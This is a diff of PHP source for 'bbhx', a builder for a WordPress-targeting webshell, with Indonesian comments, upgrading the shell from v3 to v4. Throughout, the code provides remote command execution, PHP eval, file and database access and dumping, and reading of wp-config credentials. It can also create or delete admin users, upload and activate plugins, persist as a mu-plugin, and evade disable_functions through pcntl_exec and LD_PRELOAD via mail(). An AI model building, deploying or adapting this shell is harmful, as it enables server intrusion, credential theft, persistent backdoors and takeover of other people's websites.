@@ -1,13 +1,13 @@
 <?php
 /**
  * bbhx — shell
- * payload webshell (bbhx shell v3: exec + bypass + file manager + DB + PHP eval + WP actions + panel ber-key) +
- * builder zip (plugin/revslider) + editor snippet
+ * payload webshell (bbhx shell v4: exec + bypass disable_functions (pcntl/FFI/COM/LD_PRELOAD) + file manager + DB + PHP eval +
+ * aksi WP (admin/plugin/theme/post/user/wp-config/wp-cli) + panel ber-key) + builder zip (plugin/revslider) + editor snippet
  *
  * Pecahan dari bbhx.php (monolith). Di-require oleh bbhx.php.
  */
 
-/** Kunci panel shell v3 (sekali per proses; disimpan di state shell['key']). */
+/** Kunci panel shell (sekali per proses; disimpan di state shell['key']). */
 function shell_key($reset = false) {
     static $key = null;
     if ($reset) $key = null;
@@ -15,10 +15,24 @@ function shell_key($reset = false) {
     return $key;
 }
 
-/** Tempel metadata shell v3 (kunci panel + versi) ke array shell sebelum disimpan ke state. */
+/** Tempel metadata shell (kunci panel + versi) ke array shell sebelum disimpan ke state. */
 function shell_stamp(array $shell, $key = null) {
     if ($key === null) $key = shell_key();
-    return array_merge($shell, ['key' => (string) $key, 'sv' => 3]);
+    return array_merge($shell, ['key' => (string) $key, 'sv' => 4]);
+}
+
+/**
+ * Blob .so (gzip+base64, x86_64 Linux glibc) buat bypass LD_PRELOAD via mail()/error_log().
+ * Sumber: lib/shell-ldpreload.c. Constructor .so: fork+exec /bin/sh -c "$BBHX_CMD" > "$BBHX_OUT".
+ * Kosong kalau file blob tidak ikut ter-copy (bypass LD_PRELOAD tinggal gak aktif, sisanya jalan).
+ */
+function shell_ldpreload_b64() {
+    static $b = null;
+    if ($b === null) {
+        $f = __DIR__ . DIRECTORY_SEPARATOR . 'shell-ldpreload.b64';
+        $b = is_file($f) ? trim((string) file_get_contents($f)) : '';
+    }
+    return $b;
 }
 
 // ------------------------------------------------------------------ shell payload
@@ -27,23 +41,33 @@ function shell_code($key = null) {
     $code = <<<'PHP'
 <?php
 /**
- * bbhx webshell v3 — pakai: ?bbhx=<command> | ?bbhx=panel&k=<key> | ?bbhx=info | dst
+ * bbhx webshell v4 — pakai: ?bbhx=<command> | ?bbhx=panel&k=<key> | ?bbhx=info | dst
  * Kunci panel: BBHX_KEY (di-generate bbhx, param k). Kosong = tanpa kunci.
  * Aksi bawaan (GET/POST; param bisa lewat query atau body form):
- *   panel&k=<key>                          panel HTML ber-key (terminal, files, database, PHP, info, WP actions)
- *   info                                   JSON info server + wp-config (DB_NAME/USER/PASS/HOST, prefix, wp_version, exec_engine)
+ *   panel&k=<key>                          panel HTML ber-key (terminal, files, database, PHP, WordPress, info)
+ *   info                                   JSON info server + wp-config + exec_engine + bypass (DB, prefix, wp_version)
  *   ls&d=<dir> | find&d=<dir>&q=<pola> | read&f=<file>[&b64=1] | download&f=<file>
  *   write&f=<file>&d=<base64> | upload&d=<dir>[&name=<nama>] | rm&f=<path>[&r=1] | mkdir&d=<dir> | rename&f=<src>&t=<dst> | chmod&f=<file>&m=0644
  *   sql&q=<query>                          query DB via wp-config.php (mysqli)
  *   dump[&t=tabel1,tabel2][&file=1]        dump SQL database (semua tabel / subset)
  *   wpadmin&u=<login>&p=<pass>[&e=<email>][&role=administrator]   bikin user WP via wp_insert_user
+ *   wpusers                                JSON daftar user WP (id, login, email, roles)
+ *   wpuserdel&login=<login>|&id=<id>[&reassign=<id>]              hapus user WP (wp_delete_user)
  *   wpplugins                              JSON daftar plugin WP + status aktif
+ *   wpplugin&op=activate|deactivate|delete&file=<plugin>  |  op=upload&zip=<base64 zip> (unzip ke wp-content/plugins)
+ *   wpthemes                               JSON daftar theme WP + theme aktif
+ *   wpposts[&type=post|page|attachment|any][&status=publish|draft|any][&n=50][&q=cari]   daftar post/page/media
+ *   wppost&op=create|update|delete[&id=<id>][&title=][&content=][&status=publish][&type=post][&force=1]
+ *   wpconfig                               JSON wp-config.php (path, writable, defines string, table_prefix)
+ *   wpconfig&set=<KONSTANTA>&val=<nilai>   ganti/tambah define() di wp-config.php (backup .bbhx-bak sekali)
+ *   wpconfig&restore=1                     balikin wp-config.php dari backup .bbhx-bak
  *   wpcli&c=<args>                         jalankan WP-CLI (wp di PATH / wp-cli.phar di docroot)
  *   cmd&c=<command>[&cwd=<dir>]            exec (dipakai panel)
  *   php&c=<base64>                         eval PHP (output ditangkap)
  *   persist[&f=<path>]                     copy shell ini ke path (default mu-plugin)
  *   selfdestruct&confirm=1                 hapus file ini
  * Selain nama aksi di atas = command shell biasa (GET/POST, opsional &cwd=).
+ * Exec engine: shell_exec -> exec -> system -> passthru -> popen -> proc_open -> pcntl_exec -> FFI -> COM -> LD_PRELOAD (mail).
  */
 if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
     while (ob_get_level() > 0) { @ob_end_clean(); }
@@ -72,11 +96,13 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
         foreach (['shell_exec', 'exec', 'system', 'passthru', 'popen', 'proc_open'] as $f) {
             if (function_exists($f) && !in_array($f, $dis, true)) return $f;
         }
+        if (bbhx_s_pcntl_ok()) return 'pcntl_exec';
         if (class_exists('FFI')) {
             $fe = strtolower((string) ini_get('ffi.enable'));
             if ($fe !== 'false' && $fe !== '0' && $fe !== 'off') return 'ffi';
         }
         if (class_exists('COM') && stripos(PHP_OS, 'WIN') === 0) return 'com';
+        if (bbhx_s_ldp_ready()) return 'ld_preload';
         return '';
     }
     /** Baca semua output dari pipe via FFI (popen/fgets/pclose) — fallback kalau fungsi exec di-disable. */
@@ -118,6 +144,70 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
         } catch (Throwable $e) {
             return null;
         }
+    }
+    /** Blob .so (gzip+base64) buat bypass LD_PRELOAD (lihat lib/shell-ldpreload.c). */
+    function bbhx_s_ldp_b64() { return '__BBHX_LDP__'; }
+    /** Bypass LD_PRELOAD siap? (Linux + putenv + zlib + mail/error_log + blob .so ada) */
+    function bbhx_s_ldp_ready() {
+        if (stripos(PHP_OS, 'LIN') !== 0) return false;
+        if (!function_exists('putenv') || !function_exists('gzuncompress')) return false;
+        if (!function_exists('mail') && !function_exists('error_log')) return false;
+        $b = bbhx_s_ldp_b64();
+        return $b !== '' && strpos($b, '__BBHX') !== 0;
+    }
+    /** Bypass LD_PRELOAD: tulis .so ke temp, set env (LD_PRELOAD/BBHX_CMD/BBHX_OUT), trigger mail()/error_log() → child (sendmail) muat .so → constructor jalanin command. */
+    function bbhx_s_exec_ldpreload($full) {
+        if (!bbhx_s_ldp_ready()) return null;
+        $raw = @base64_decode(bbhx_s_ldp_b64(), true);
+        $so = ($raw !== false && $raw !== '') ? @gzuncompress($raw) : false;
+        if ($so === false || $so === '') return null;
+        $dir = rtrim(sys_get_temp_dir(), '/\\');
+        if ($dir === '' || !@is_dir($dir) || !@is_writable($dir)) return null;
+        $rid = bin2hex(random_bytes(6));
+        $soFile = $dir . '/.bbhx-' . $rid . '.so';
+        $outFile = $dir . '/.bbhx-' . $rid . '.out';
+        if (@file_put_contents($soFile, $so) === false) return null;
+        @chmod($soFile, 0700);
+        @unlink($outFile);
+        $old = [];
+        foreach (['LD_PRELOAD', 'BBHX_CMD', 'BBHX_OUT'] as $k) { $v = @getenv($k); $old[$k] = $v === false ? null : (string) $v; }
+        @putenv('LD_PRELOAD=' . $soFile);
+        @putenv('BBHX_CMD=' . str_replace("\0", '', $full));
+        @putenv('BBHX_OUT=' . $outFile);
+        try {
+            if (function_exists('mail')) { @mail('bbhx@localhost', 'bbhx', 'bbhx'); }
+            else { @error_log('bbhx', 1, 'bbhx@localhost'); }
+        } catch (Throwable $e) {}
+        foreach ($old as $k => $v) { @putenv($v === null ? $k : $k . '=' . $v); }
+        $out = @is_file($outFile) ? (string) @file_get_contents($outFile) : null;
+        @unlink($soFile);
+        @unlink($outFile);
+        return $out;
+    }
+    /** pcntl_exec tersedia & tidak di-disable? (Linux/Unix) */
+    function bbhx_s_pcntl_ok() {
+        if (stripos(PHP_OS, 'WIN') === 0) return false;
+        $dis = bbhx_s_disabled();
+        return function_exists('pcntl_fork') && function_exists('pcntl_exec') && function_exists('pcntl_waitpid')
+            && !in_array('pcntl_exec', $dis, true) && !in_array('pcntl_fork', $dis, true);
+    }
+    /** Bypass pcntl_exec: fork → child exec /bin/sh -c <cmd> (output ke file temp) → parent waitpid → baca file. */
+    function bbhx_s_exec_pcntl($full) {
+        if (!bbhx_s_pcntl_ok()) return null;
+        $dir = rtrim(sys_get_temp_dir(), '/\\');
+        if ($dir === '' || !@is_dir($dir) || !@is_writable($dir)) return null;
+        $of = $dir . '/.bbhx-' . bin2hex(random_bytes(6)) . '.out';
+        $pid = @pcntl_fork();
+        if ($pid === -1) return null;
+        if ($pid === 0) {
+            @pcntl_exec('/bin/sh', ['-c', $full . ' > ' . escapeshellarg($of) . ' 2>&1']);
+            if (function_exists('posix_kill')) @posix_kill(@getmypid(), 9);
+            exit(127);
+        }
+        @pcntl_waitpid($pid, $st);
+        $out = @is_file($of) ? (string) @file_get_contents($of) : null;
+        @unlink($of);
+        return $out;
     }
     function bbhx_s_exec($cmd, $cwd = null) {
         $cmd = (string) $cmd;
@@ -161,8 +251,10 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
                 @proc_close($p);
             }
         }
+        if ($out === null && bbhx_s_pcntl_ok()) { $out = bbhx_s_exec_pcntl($full); }
         if ($out === null) { $out = bbhx_s_exec_ffi($full); }
         if ($out === null) { $out = bbhx_s_exec_com($full); }
+        if ($out === null && bbhx_s_ldp_ready()) { $out = bbhx_s_exec_ldpreload($full); }
         if ($out === null || $out === false) {
             return '[bbhx] semua exec function disabled' . ($dis ? ' (disable_functions=' . implode(',', $dis) . ')' : '');
         }
@@ -251,6 +343,215 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
         $out = bbhx_s_exec($cmd);
         return ['ok' => true, 'cmd' => $cmd, 'output' => $out];
     }
+    function bbhx_s_wpthemes() {
+        if (!bbhx_s_wp_load()) return ['ok' => false, 'error' => 'wp-load.php tidak ketemu / gagal load WordPress'];
+        $cur = function_exists('get_stylesheet') ? (string) get_stylesheet() : '';
+        $all = function_exists('wp_get_themes') ? wp_get_themes() : [];
+        $items = [];
+        foreach ((array) $all as $slug => $t) {
+            $name = ''; $ver = '';
+            if (is_object($t)) {
+                if (method_exists($t, 'get')) { $name = (string) $t->get('Name'); $ver = (string) $t->get('Version'); }
+                elseif (isset($t->Name)) { $name = (string) $t->Name; }
+            }
+            $items[] = ['slug' => (string) $slug, 'name' => $name, 'version' => $ver, 'active' => ((string) $slug === $cur)];
+        }
+        return ['ok' => true, 'current' => $cur, 'count' => count($items), 'items' => $items];
+    }
+    function bbhx_s_wpplugin($op, $file, $zip) {
+        $op = strtolower(trim((string) $op));
+        $file = ltrim(str_replace('\\', '/', trim((string) $file)), '/');
+        if (!in_array($op, ['activate', 'deactivate', 'delete', 'upload'], true)) return ['ok' => false, 'error' => 'op harus activate|deactivate|delete|upload'];
+        if (!bbhx_s_wp_load()) return ['ok' => false, 'error' => 'wp-load.php tidak ketemu / gagal load WordPress'];
+        $plugDir = rtrim(WP_PLUGIN_DIR, '/\\');
+        if ($op === 'upload') {
+            $raw = @base64_decode(preg_replace('/\s+/', '', (string) $zip), true);
+            if ($raw === false || $raw === '') return ['ok' => false, 'error' => 'zip base64 kosong / tidak valid'];
+            $tmp = rtrim(sys_get_temp_dir(), '/\\') . '/bbhx-' . bin2hex(random_bytes(4)) . '.zip';
+            if (@file_put_contents($tmp, $raw) === false) return ['ok' => false, 'error' => 'gagal tulis zip sementara'];
+            $n = 0;
+            if (class_exists('ZipArchive')) {
+                $z = new ZipArchive();
+                if ($z->open($tmp) === true) {
+                    for ($i = 0; $i < $z->numFiles; $i++) {
+                        $nm = str_replace('\\', '/', (string) $z->getNameIndex($i));
+                        if ($nm === '' || strpos($nm, '..') !== false || substr($nm, 0, 1) === '/') continue;
+                        $out = $plugDir . '/' . $nm;
+                        if (substr($nm, -1) === '/') { if (!@is_dir($out)) @mkdir($out, 0755, true); continue; }
+                        $dd = dirname($out);
+                        if (!@is_dir($dd)) @mkdir($dd, 0755, true);
+                        $data = $z->getFromIndex($i);
+                        if ($data !== false && @file_put_contents($out, $data) !== false) $n++;
+                    }
+                    $z->close();
+                }
+            }
+            if ($n === 0) {
+                if (!function_exists('WP_Filesystem')) @include_once rtrim(ABSPATH, '/\\') . '/wp-admin/includes/file.php';
+                @ob_start();
+                $uf = null;
+                try { if (function_exists('unzip_file') && @WP_Filesystem()) $uf = @unzip_file($tmp, $plugDir); } catch (Throwable $e) {}
+                @ob_end_clean();
+                if (is_wp_error($uf)) { @unlink($tmp); return ['ok' => false, 'error' => $uf->get_error_message()]; }
+                if ($uf === true) $n = 1;
+            }
+            @unlink($tmp);
+            if ($n === 0) return ['ok' => false, 'error' => 'unzip gagal (ZipArchive tidak ada & WP_Filesystem/unzip_file gagal)'];
+            return ['ok' => true, 'op' => 'upload', 'dir' => $plugDir, 'files' => $n, 'note' => 'plugin ter-unzip; aktifkan dengan op=activate'];
+        }
+        if ($file === '' || strpos($file, '..') !== false) return ['ok' => false, 'error' => 'file plugin tidak valid'];
+        if (!function_exists('activate_plugin')) @include_once rtrim(ABSPATH, '/\\') . '/wp-admin/includes/plugin.php';
+        if (!function_exists('is_plugin_active')) return ['ok' => false, 'error' => 'plugin.php tidak tersedia'];
+        if ($op === 'activate') {
+            if (!@is_file($plugDir . '/' . $file)) return ['ok' => false, 'error' => 'file plugin tidak ada: ' . $file];
+            $r = activate_plugin($file);
+            if (is_wp_error($r)) {
+                if (is_plugin_active($file)) return ['ok' => true, 'op' => 'activate', 'plugin' => $file, 'active' => true, 'warning' => $r->get_error_message()];
+                return ['ok' => false, 'error' => $r->get_error_message()];
+            }
+            return ['ok' => true, 'op' => 'activate', 'plugin' => $file, 'active' => is_plugin_active($file)];
+        }
+        if ($op === 'deactivate') {
+            deactivate_plugins([$file]);
+            return ['ok' => true, 'op' => 'deactivate', 'plugin' => $file, 'active' => is_plugin_active($file)];
+        }
+        if (is_plugin_active($file)) deactivate_plugins([$file]);
+        $target = (strpos($file, '/') !== false) ? $plugDir . '/' . dirname($file) : $plugDir . '/' . $file;
+        if (!@file_exists($target)) return ['ok' => false, 'error' => 'plugin tidak ada: ' . $target];
+        $rd = realpath($plugDir); $rt = realpath($target);
+        if ($rd === false || $rt === false || strpos($rt, $rd) !== 0 || $rt === $rd) return ['ok' => false, 'error' => 'path plugin di luar wp-content/plugins'];
+        $ok = bbhx_s_rrm($rt);
+        return $ok ? ['ok' => true, 'op' => 'delete', 'plugin' => $file, 'deleted' => $rt] : ['ok' => false, 'error' => 'gagal hapus: ' . $rt];
+    }
+    function bbhx_s_wpposts($type, $status, $n, $q) {
+        if (!bbhx_s_wp_load()) return ['ok' => false, 'error' => 'wp-load.php tidak ketemu / gagal load WordPress'];
+        $type = trim((string) $type); if ($type === '') $type = 'post';
+        $status = trim((string) $status); if ($status === '') $status = 'any';
+        $n = (int) $n; if ($n <= 0) $n = 50; if ($n > 200) $n = 200;
+        $a = [
+            'post_type' => $type === 'any' ? 'any' : array_map('trim', explode(',', $type)),
+            'post_status' => $status === 'any' ? 'any' : array_map('trim', explode(',', $status)),
+            'numberposts' => $n, 'orderby' => 'date', 'order' => 'DESC',
+        ];
+        if (trim((string) $q) !== '') $a['s'] = (string) $q;
+        $items = [];
+        foreach ((array) get_posts($a) as $p) {
+            $items[] = [
+                'id' => (int) $p->ID, 'title' => (string) get_the_title($p), 'type' => (string) $p->post_type,
+                'status' => (string) $p->post_status, 'date' => (string) $p->post_date, 'author' => (int) $p->post_author,
+                'url' => (string) get_permalink($p),
+            ];
+        }
+        return ['ok' => true, 'count' => count($items), 'items' => $items];
+    }
+    function bbhx_s_wppost($op, array $a) {
+        if (!bbhx_s_wp_load()) return ['ok' => false, 'error' => 'wp-load.php tidak ketemu / gagal load WordPress'];
+        $op = strtolower(trim((string) $op));
+        if ($op === 'create' || $op === 'update') {
+            $title = isset($a['title']) ? (string) $a['title'] : '';
+            $content = isset($a['content']) ? (string) $a['content'] : '';
+            $status = (isset($a['status']) && trim((string) $a['status']) !== '') ? trim((string) $a['status']) : 'publish';
+            $type = (isset($a['type']) && trim((string) $a['type']) !== '') ? trim((string) $a['type']) : 'post';
+            if ($op === 'create') {
+                if ($title === '' && $content === '') return ['ok' => false, 'error' => 'title/content kosong'];
+                $id = wp_insert_post(['post_title' => $title, 'post_content' => $content, 'post_status' => $status, 'post_type' => $type], true);
+                if (is_wp_error($id)) return ['ok' => false, 'error' => $id->get_error_message()];
+                return ['ok' => true, 'op' => 'create', 'id' => (int) $id, 'url' => (string) get_permalink($id)];
+            }
+            $id = isset($a['id']) ? (int) $a['id'] : 0;
+            if ($id <= 0) return ['ok' => false, 'error' => 'id kosong'];
+            $cur = get_post($id);
+            if (!$cur) return ['ok' => false, 'error' => 'post tidak ada: #' . $id];
+            $u = ['ID' => $id];
+            if (isset($a['title'])) $u['post_title'] = $title;
+            if (isset($a['content'])) $u['post_content'] = $content;
+            if (isset($a['status']) && trim((string) $a['status']) !== '') $u['post_status'] = $status;
+            $r = wp_update_post($u, true);
+            if (is_wp_error($r)) return ['ok' => false, 'error' => $r->get_error_message()];
+            return ['ok' => true, 'op' => 'update', 'id' => (int) $r];
+        }
+        if ($op === 'delete') {
+            $id = isset($a['id']) ? (int) $a['id'] : 0;
+            if ($id <= 0) return ['ok' => false, 'error' => 'id kosong'];
+            $force = !(isset($a['force']) && (string) $a['force'] === '0');
+            $r = wp_delete_post($id, $force);
+            if (!$r) return ['ok' => false, 'error' => 'gagal hapus post #' . $id];
+            return ['ok' => true, 'op' => 'delete', 'id' => $id, 'force' => $force];
+        }
+        return ['ok' => false, 'error' => 'op harus create|update|delete'];
+    }
+    function bbhx_s_wpusers() {
+        if (!bbhx_s_wp_load()) return ['ok' => false, 'error' => 'wp-load.php tidak ketemu / gagal load WordPress'];
+        $items = [];
+        foreach ((array) get_users(['number' => 200, 'orderby' => 'ID', 'order' => 'ASC']) as $u) {
+            $items[] = ['id' => (int) $u->ID, 'login' => (string) $u->user_login, 'email' => (string) $u->user_email, 'roles' => array_values((array) $u->roles), 'registered' => (string) $u->user_registered];
+        }
+        return ['ok' => true, 'count' => count($items), 'items' => $items];
+    }
+    function bbhx_s_wpdeluser($login, $id, $reassign) {
+        if (!bbhx_s_wp_load()) return ['ok' => false, 'error' => 'wp-load.php tidak ketemu / gagal load WordPress'];
+        if (!function_exists('wp_delete_user')) @include_once rtrim(ABSPATH, '/\\') . '/wp-admin/includes/user.php';
+        if (!function_exists('wp_delete_user')) return ['ok' => false, 'error' => 'wp_delete_user() tidak tersedia'];
+        $u = null;
+        if ((int) $id > 0) $u = get_user_by('id', (int) $id);
+        if (!$u && trim((string) $login) !== '') $u = get_user_by('login', trim((string) $login));
+        if (!$u) return ['ok' => false, 'error' => 'user tidak ketemu'];
+        $ru = (int) $reassign > 0 ? (int) $reassign : 0;
+        if ($ru > 0 && !get_user_by('id', $ru)) return ['ok' => false, 'error' => 'reassign user tidak ketemu: #' . $ru];
+        $ok = wp_delete_user($u->ID, $ru > 0 ? $ru : null);
+        if (!$ok) return ['ok' => false, 'error' => 'gagal hapus user: ' . $u->user_login];
+        return ['ok' => true, 'id' => (int) $u->ID, 'login' => (string) $u->user_login, 'reassign' => $ru > 0 ? $ru : null];
+    }
+    function bbhx_s_wpconfig_get() {
+        $p = bbhx_s_wpconfig_path();
+        if ($p === '') return ['ok' => false, 'error' => 'wp-config.php tidak ketemu'];
+        $src = (string) @file_get_contents($p);
+        $defs = [];
+        if (preg_match_all('/define\s*\(\s*([\'"])([A-Za-z0-9_]+)\1\s*,\s*([\'"])((?:\\\\.|(?!\3).)*)\3\s*\)/i', $src, $m, PREG_SET_ORDER)) {
+            foreach ($m as $x) $defs[$x[2]] = stripslashes($x[4]);
+        }
+        $prefix = '';
+        if (preg_match('/\$table_prefix\s*=\s*[\'"]([^\'"]+)[\'"]/', $src, $m2)) $prefix = $m2[1];
+        return ['ok' => true, 'path' => $p, 'writable' => @is_writable($p), 'bytes' => strlen($src), 'backup' => @is_file($p . '.bbhx-bak'), 'defines' => $defs, 'table_prefix' => $prefix];
+    }
+    function bbhx_s_wpconfig_set($key, $val) {
+        $key = trim((string) $key);
+        if (!preg_match('/^[A-Za-z_][A-Za-z0-9_]*$/', $key)) return ['ok' => false, 'error' => 'nama konstanta tidak valid (A-Za-z0-9_)'];
+        $p = bbhx_s_wpconfig_path();
+        if ($p === '') return ['ok' => false, 'error' => 'wp-config.php tidak ketemu'];
+        if (!@is_writable($p)) return ['ok' => false, 'error' => 'wp-config.php tidak writable: ' . $p];
+        $src = (string) @file_get_contents($p);
+        if ($src === '') return ['ok' => false, 'error' => 'gagal baca wp-config.php'];
+        $lit = "'" . str_replace(['\\', "'"], ['\\\\', "\\'"], (string) $val) . "'";
+        $line = "define( '" . $key . "', " . $lit . " );";
+        $re = '/define\s*\(\s*([\'"])' . preg_quote($key, '/') . '\1\s*,\s*(?:\'(?:\\\\.|[^\'\\\\])*\'|"(?:\\\\.|[^"\\\\])*"|[^)]*)\)\s*;?/i';
+        $n = 0;
+        $new = preg_replace_callback($re, function () use ($line, &$n) { $n++; return $line; }, $src);
+        if ($new === null) return ['ok' => false, 'error' => 'regex error'];
+        if ($n === 0) {
+            $ins = $line . "\n";
+            if (preg_match('/^[ \t]*\/\*.*stop editing.*\*\/[ \t]*$/mi', $new, $m, PREG_OFFSET_CAPTURE)) $pos = $m[0][1];
+            elseif (preg_match('/^[ \t]*require(?:_once)?\b[^\n]*wp-settings\.php/mi', $new, $m, PREG_OFFSET_CAPTURE)) $pos = $m[0][1];
+            else $pos = strlen($new);
+            $new = substr($new, 0, $pos) . $ins . substr($new, $pos);
+        }
+        $bak = $p . '.bbhx-bak';
+        if (!@is_file($bak)) @copy($p, $bak);
+        if (@file_put_contents($p, $new) === false) return ['ok' => false, 'error' => 'gagal tulis wp-config.php'];
+        if (function_exists('opcache_invalidate')) @opcache_invalidate($p, true);
+        return ['ok' => true, 'path' => $p, 'key' => $key, 'action' => $n > 0 ? 'replaced' : 'added', 'backup' => $bak];
+    }
+    function bbhx_s_wpconfig_restore() {
+        $p = bbhx_s_wpconfig_path();
+        if ($p === '') return ['ok' => false, 'error' => 'wp-config.php tidak ketemu'];
+        $bak = $p . '.bbhx-bak';
+        if (!@is_file($bak)) return ['ok' => false, 'error' => 'backup tidak ada: ' . $bak];
+        if (!@is_writable($p)) return ['ok' => false, 'error' => 'wp-config.php tidak writable: ' . $p];
+        if (!@copy($bak, $p)) return ['ok' => false, 'error' => 'gagal restore dari ' . $bak];
+        if (function_exists('opcache_invalidate')) @opcache_invalidate($p, true);
+        @unlink($bak);
+        return ['ok' => true, 'path' => $p, 'restored_from' => $bak];
+    }
     function bbhx_s_dump($only, $file) {
         list($m, $err) = bbhx_s_db();
         if (!$m) return ['ok' => false, 'error' => $err];
@@ -317,8 +618,14 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
             'server_name' => (string) ($_SERVER['SERVER_NAME'] ?? ''),
             'https' => (!empty($_SERVER['HTTPS']) && $_SERVER['HTTPS'] !== 'off') ? 1 : 0,
             'self' => BBHX_SELF, 'self_url' => bbhx_s_url(BBHX_SELF),
-            'shell_version' => 3, 'key_required' => (BBHX_KEY !== '') ? 1 : 0,
+            'shell_version' => 4, 'key_required' => (BBHX_KEY !== '') ? 1 : 0,
             'exec_engine' => bbhx_s_engine(),
+            'bypass' => [
+                'pcntl_exec' => bbhx_s_pcntl_ok(),
+                'ffi' => class_exists('FFI'),
+                'com' => (class_exists('COM') && stripos(PHP_OS, 'WIN') === 0),
+                'ld_preload' => bbhx_s_ldp_ready(),
+            ],
             'disable_functions' => implode(',', bbhx_s_disabled()),
             'open_basedir' => (string) ini_get('open_basedir'),
             'memory_limit' => (string) ini_get('memory_limit'),
@@ -336,8 +643,10 @@ if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
                 'zip' => class_exists('ZipArchive'),
                 'posix' => function_exists('posix_geteuid'),
                 'proc_open' => function_exists('proc_open'),
+                'pcntl' => function_exists('pcntl_fork') && function_exists('pcntl_exec'),
                 'ffi' => class_exists('FFI'),
                 'com' => class_exists('COM'),
+                'ld_preload' => bbhx_s_ldp_ready(),
                 'wp_cli_phar' => (function_exists('bbhx_s_which') && bbhx_s_which('wp') !== '') || @is_file(rtrim((string) ($_SERVER['DOCUMENT_ROOT'] ?? ''), '/\\') . '/wp-cli.phar'),
             ],
         ];
@@ -519,7 +828,7 @@ a{color:var(--a)}
 textarea{width:100%;min-height:38vh;resize:vertical}
 </style></head><body>
 <header><b>bbhx panel</b><span id="hdrinfo">loading...</span></header>
-<nav><button data-t="term" class="on">Terminal</button><button data-t="files">Files</button><button data-t="db">Database</button><button data-t="php">PHP</button><button data-t="info">Info</button></nav>
+<nav><button data-t="term" class="on">Terminal</button><button data-t="files">Files</button><button data-t="db">Database</button><button data-t="php">PHP</button><button data-t="wp">WordPress</button><button data-t="info">Info</button></nav>
 <main>
 <section id="term" class="on">
 <div class="row"><span class="muted">cwd</span><input id="tcwd" class="grow" placeholder="(default)"><button id="tclear">Clear</button></div>
@@ -547,6 +856,15 @@ textarea{width:100%;min-height:38vh;resize:vertical}
 <div class="row"><button class="p" id="prun">Run</button></div>
 <pre id="pout">-</pre>
 </section>
+<section id="wp">
+<div class="row"><button id="wpu">Users</button><button id="wpp">Plugins</button><button id="wpt">Themes</button><button id="wppo">Posts</button><button id="wpc">wp-config</button></div>
+<div class="row"><select id="wp_type"><option value="post">post</option><option value="page">page</option><option value="attachment">attachment</option><option value="any">any</option></select><select id="wp_status"><option value="any">any</option><option value="publish">publish</option><option value="draft">draft</option></select><input id="wp_q" class="grow" placeholder="search"><button id="wp_load">Load posts</button></div>
+<pre id="wpout">-</pre>
+<div class="fs" id="wptable" style="display:none"><table><thead id="wphead"></thead><tbody id="wpbody"></tbody></table></div>
+<div id="wpcfgbox" style="display:none">
+<div class="row"><input id="wpck" class="grow" placeholder="KONSTANTA (mis. WP_DEBUG)"><input id="wpcv" class="grow" placeholder="nilai"><button class="p" id="wpcset">Set define</button><button id="wpcrest" class="err">Restore backup</button></div>
+</div>
+</section>
 <section id="info">
 <div class="row"><button id="iref">Refresh</button><button id="ipersist">Persist ke mu-plugin</button><button id="iself" class="err">Self-destruct</button></div>
 <pre id="iout">-</pre>
@@ -563,7 +881,7 @@ function jget(u){return fetch(u).then(function(r){return r.json()})}
 function esc(s){return String(s==null?'':s).replace(/[&<>"]/g,function(c){return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]})}
 function size(n){n=Number(n)||0;if(n<1024)return n+' B';if(n<1048576)return (n/1024).toFixed(1)+' KB';if(n<1073741824)return (n/1048576).toFixed(1)+' MB';return (n/1073741824).toFixed(2)+' GB'}
 function dt(t){if(!t)return '';return new Date(t*1000).toLocaleString()}
-function tab(t){var bs=document.querySelectorAll('nav button');for(var i=0;i<bs.length;i++){bs[i].className=bs[i].getAttribute('data-t')===t?'on':''}var ss=document.querySelectorAll('main section');for(var j=0;j<ss.length;j++){ss[j].className=ss[j].id===t?'on':''}if(t==='info')loadInfo()}
+function tab(t){var bs=document.querySelectorAll('nav button');for(var i=0;i<bs.length;i++){bs[i].className=bs[i].getAttribute('data-t')===t?'on':''}var ss=document.querySelectorAll('main section');for(var j=0;j<ss.length;j++){ss[j].className=ss[j].id===t?'on':''}if(t==='info')loadInfo();if(t==='wp'&&!curWp)loadWp('users')}
 var nb=document.querySelectorAll('nav button');for(var i=0;i<nb.length;i++){nb[i].onclick=function(){tab(this.getAttribute('data-t'))}}
 var hist=[],hp=0;
 function term(cmd){if(!cmd)return;hist.push(cmd);hp=hist.length;var out=$('tout');out.textContent+='\n$ '+cmd+'\n';fetch(U('cmd'),{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:qs({c:cmd,cwd:$('tcwd').value})}).then(function(r){return r.text()}).then(function(t){out.textContent+=t+(t.slice(-1)==='\n'?'':'\n');out.scrollTop=out.scrollHeight})}
@@ -590,11 +908,33 @@ $('fref').onclick=function(){loadDir(cur)};
 function runDb(){var q=$('dbsql').value;if(!q)return;fetch(U('sql'),{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:qs({q:q})}).then(function(r){return r.json()}).then(function(j){$('dbtable').style.display='none';if(!j.ok){$('dbout').textContent='ERROR: '+j.error;$('dbout').className='err';return}if(j.type==='exec'){$('dbout').textContent='OK: '+j.affected+' row(s) affected, insert_id='+j.insert_id;$('dbout').className='ok';return}$('dbout').textContent=j.count+' row(s)'+(j.truncated?' (dipotong 2000)':'');$('dbout').className='';var h='<tr>';for(var c=0;c<j.columns.length;c++)h+='<th>'+esc(j.columns[c])+'</th>';h+='</tr>';$('dbhead').innerHTML=h;var b='';for(var r=0;r<j.rows.length;r++){b+='<tr>';for(var k=0;k<j.rows[r].length;k++){b+='<td>'+esc(j.rows[r][k])+'</td>'}b+='</tr>'}$('dbbody').innerHTML=b;$('dbtable').style.display='block'})}
 $('dbrun').onclick=runDb;$('dbsql').onkeydown=function(e){if(e.key==='Enter')runDb()};
 $('prun').onclick=function(){var enc=btoa(unescape(encodeURIComponent($('pcode').value)));fetch(U('php'),{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:qs({c:enc})}).then(function(r){return r.text()}).then(function(t){$('pout').textContent=t||'(kosong)'})};
